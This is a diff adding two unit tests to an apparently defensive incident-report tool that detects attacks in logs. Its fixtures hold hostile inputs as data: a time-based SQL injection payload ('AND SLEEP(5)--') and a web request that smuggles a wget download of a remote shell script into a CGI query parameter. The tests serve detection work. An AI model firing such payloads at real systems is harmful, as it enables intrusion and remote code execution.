@@ -268,6 +268,17 @@ class IncidentReportTest(unittest.TestCase):
         for i in range(25):
             self.assertIn(f"{i}' AND SLEEP(5)--", fold)
 
+    def test_a_fold_does_not_repeat_what_its_payloads_share(self):
+        # less is better: 25 lines of "1x, first <same time>" repeat what the pattern line already says
+        steps = self.md[self.md.find("## Steps"):self.md.find("## Context")]
+        fold = steps[steps.find("<details>"):steps.find("</details>")]
+        self.assertNotIn("x, first", fold)
+        self.assertIn("- `7' AND SLEEP(5)--`", fold)
+        hfold = self.html_raw[self.html_raw.find("The 25 payloads"):]
+        hfold = hfold[:hfold.find("</details>")]
+        self.assertNotIn("x, first", hfold)
+        self.assertIn("7&#x27; AND SLEEP(5)--", hfold.replace("&#39;", "&#x27;"))
+
     def test_scope_lines_end_with_a_period(self):
         scope = self.md[self.md.find("## Scope and limits"):]
         self.assertRegex(scope, r"- Sources read: [^\n]*\.\n")
@@ -515,6 +526,20 @@ class ShellCommandTest(unittest.TestCase):
         steps = incident.build(res, set())["steps"]
         self.assertEqual([s["f"]["title"] for s in steps], ["Shell command", "Command injection"])
         self.assertEqual(res["findings"][0]["title"], "Command injection")      # the analyzer's own result is kept
+
+    def test_one_rule_is_one_criterion_under_both_titles(self):
+        # synthetic render, 11.18: Scope listed "Criterion: Command injection" and "Criterion: Shell command" with the
+        # same text
+        from voyager.analyzers import incident
+        proc = json.dumps({"ID": "1764590000.1:4", "SYSCALL": {"exe": "/bin/sh", "pid": 7}, "EXECVE": {"argc": 3, "ARGV": [
+            "/bin/sh", "-c", "curl -s https://example.org/"]}})
+        req = f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"
+        res = {"hits": [{"t": 100, "host": "app-01", "raw": proc}, {"t": 200, "host": "web-01", "raw": req}],
+               "findings": [{"id": f"d{i}", "rule": "web.cmd", "title": "Command injection", "source": "os",
+                             "t0": 100 * i, "t1": None, "count": 1, "sev": "high", "criterion": "a shell chained",
+                             "detail": "", "hits": [i - 1]} for i in (1, 2)]}
+        crit = [(k, v) for k, v in incident.scope(res, incident.build(res, set())) if k.startswith("Criterion")]
+        self.assertEqual(crit, [("Criterion: Command injection, Shell command", "a shell chained.")])
 
 
 class SameEventsTest(unittest.TestCase):
